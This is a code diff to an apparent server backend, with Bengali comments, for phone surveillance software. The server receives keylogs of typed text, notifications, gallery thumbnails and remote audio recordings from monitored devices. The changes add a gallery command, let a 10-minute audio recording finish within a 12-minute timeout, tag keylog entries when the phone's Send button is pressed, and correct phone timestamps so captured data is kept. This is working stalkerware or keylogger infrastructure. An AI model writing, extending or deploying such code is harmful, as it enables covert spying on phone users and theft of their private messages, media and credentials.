@@ -28,10 +28,13 @@ const CMD_TYPES = new Set([
   'apps',
   'files',
   'keys',
+  'gallery',
 ]);
 const MAX_UPLOAD = 95 * 1024 * 1024; // free plan request body limit is 100 MB
 const SESSION_TTL = 1000 * 60 * 60 * 24 * 30; // 30 days
-const COMMAND_TIMEOUT = 1000 * 60 * 3; // a claimed command must finish in 3 min
+// একটা কমান্ড নেওয়ার পর এত সময়ের মধ্যে শেষ না হলে ব্যর্থ ধরা হয়।
+// ১০ মিনিটের অডিও রেকর্ডিং + আপলোডও যেন শেষ হতে পারে, তাই ১২ মিনিট।
+const COMMAND_TIMEOUT = 1000 * 60 * 12;
 
 const EXT = {
   'image/jpeg': 'jpg',
@@ -115,6 +118,17 @@ const clampInt = (v, min, max, fallback = 0) => {
   if (!Number.isFinite(n)) return fallback;
   return Math.min(Math.max(n, min), max);
 };
+
+/**
+ * ফোনের ঘড়ি ভুল থাকতে পারে (ভবিষ্যতের তারিখ দেখালে ফাইল কোনোদিন মুছত না)।
+ * সার্ভারের সময়ের চেয়ে ৫ মিনিটের বেশি এগিয়ে থাকলে সার্ভারের সময়ই ব্যবহার করা হয়।
+ */
+const PHONE_CLOCK_SKEW = 5 * 60 * 1000;
+function phoneTs(value, now) {
+  const n = clampInt(value, 0, Number.MAX_SAFE_INTEGER, 0);
+  if (!n) return now;
+  return n > now + PHONE_CLOCK_SKEW ? now : n;
+}
 
 /* ------------------------------------------------------------- cors / json */
 
@@ -302,7 +316,16 @@ async function getMediaStats(env, now, force) {
   return fresh;
 }
 
-async function invalidateMediaStats(env) {
+/**
+ * গ্যালারি সিঙ্কে একবারে ১৫০টা থাম্বনেইল আসে — প্রতিবার ক্যাশ মুছলে
+ * D1-এ বাড়তি লেখা হয়। তাই ৩০ সেকেন্ডে সর্বোচ্চ একবারই ক্যাশ বাতিল করা হয়।
+ */
+const STATS_BUST_INTERVAL = 30 * 1000;
+let lastStatsBust = 0;
+
+async function invalidateMediaStats(env, now = Date.now()) {
+  if (now - lastStatsBust < STATS_BUST_INTERVAL) return;
+  lastStatsBust = now;
   try {
     await env.DB.prepare("DELETE FROM settings WHERE key = 'media_stats'").run();
   } catch (_) {
@@ -624,6 +647,22 @@ async function handleApi(req, env, url) {
     // ফোন থেকে পাঠানো হওয়া কী-লগ (টাইপ করা লেখা / কীবোর্ড ইভেন্ট) — batch আকারে
     if (p === '/api/device/keys' && method === 'POST') {
       return await deviceKeys(req, env, now);
+    }
+
+    // ফোন বুঝতে পারে লেখাটা পাঠানো হয়ে গেছে (Send বাটনে চাপ) — শেষ এন্ট্রিটা ট্যাগ করে
+    if (p === '/api/device/keys/sent' && method === 'POST') {
+      const body = await readJson(req);
+      const app = String(body.app || '').slice(0, 120);
+      const at = phoneTs(body.at, now);
+      const since = Math.max(at - 10 * 60 * 1000, now - 86400000);
+      await env.DB.prepare(
+        `UPDATE keys SET sent = 1 WHERE id = (
+           SELECT id FROM keys WHERE device_id = ?1 AND app = ?2 AND created_at >= ?3
+           ORDER BY created_at DESC LIMIT 1)`,
+      )
+        .bind(deviceIdOf(req), app, since)
+        .run();
+      return json({ ok: true }, 200, req, env);
     }
 
     if (p === '/api/device/media/thumb' && method === 'POST') {
@@ -979,7 +1018,7 @@ async function handleApi(req, env, url) {
       where.push(`(text LIKE ?${i} OR app LIKE ?${i})`);
     }
     let sql =
-      'SELECT k.id, k.device_id, k.app, k.text, k.created_at, d.label AS device_label ' +
+      'SELECT k.id, k.device_id, k.app, k.text, k.created_at, k.sent, d.label AS device_label ' +
       'FROM keys k LEFT JOIN devices d ON d.id = k.device_id';
     if (where.length) sql += ' WHERE ' + where.join(' AND ');
     params.push(limit);
@@ -1379,7 +1418,7 @@ async function deviceNotifications(req, env, now) {
     const title = String(it.title || '').slice(0, 300);
     const text = String(it.body || '').slice(0, 2000);
     const app = String(it.app || '').slice(0, 80);
-    const postedAt = clampInt(it.postedAt, 0, Number.MAX_SAFE_INTEGER, now);
+    const postedAt = phoneTs(it.postedAt, now);
     stmts.push(
       env.DB.prepare(
         `INSERT INTO notifications (id, package, app_label, title, body, posted_at, device_id, created_at)
@@ -1406,11 +1445,15 @@ async function deviceKeys(req, env, now) {
   const stmts = [];
   const devId = deviceIdOf(req);
   for (const it of incoming) {
-    const text = String((it && it.text) || '')
+    // ফোন "text" পাঠায়; পুরোনো অ্যাপ ভার্সন "t" পাঠাত — দুটোই নেওয়া হয়
+    const text = String((it && (it.text || it.t)) || '')
       .replace(/[\r\n\t]/g, ' ')
       .trim()
       .slice(0, 2000);
     if (!text) continue;
+    const at = phoneTs(it && it.at, now);
+    // ফোনের ঘড়ি অনেক পিছিয়ে থাকলেও যেন সাথে সাথে মুছে না যায়
+    const createdAt = Math.max(at, now - KEYLOG_RETENTION_DAYS * 86400000 + 60000);
     stmts.push(
       env.DB.prepare(
         `INSERT INTO keys (id, device_id, app, text, created_at, sent) VALUES (?1, ?2, ?3, ?4, ?5, ?6)`,
@@ -1419,7 +1462,7 @@ async function deviceKeys(req, env, now) {
         devId,
         String((it && it.app) || '').slice(0, 120),
         text,
-        clampInt((it && it.at) || now, 0, Number.MAX_SAFE_INTEGER, now),
+        createdAt,
         it && it.sent === true ? 1 : 0,
       ),
     );
@@ -1469,7 +1512,7 @@ async function deviceThumbUpload(req, env, url, now) {
   const origMime = String(
     url.searchParams.get('mime') || (kind === 'photo' ? 'image/jpeg' : 'video/mp4'),
   ).slice(0, 80);
-  const postedAt = clampInt(url.searchParams.get('postedAt'), 0, Number.MAX_SAFE_INTEGER, now);
+  const postedAt = phoneTs(url.searchParams.get('postedAt'), now);
   const duration = clampInt(url.searchParams.get('duration'), 0, 3600, 0);
   const origSize = clampInt(url.searchParams.get('size'), 0, Number.MAX_SAFE_INTEGER, 0);
   const ct = (req.headers.get('content-type') || 'image/jpeg').split(';')[0].trim();
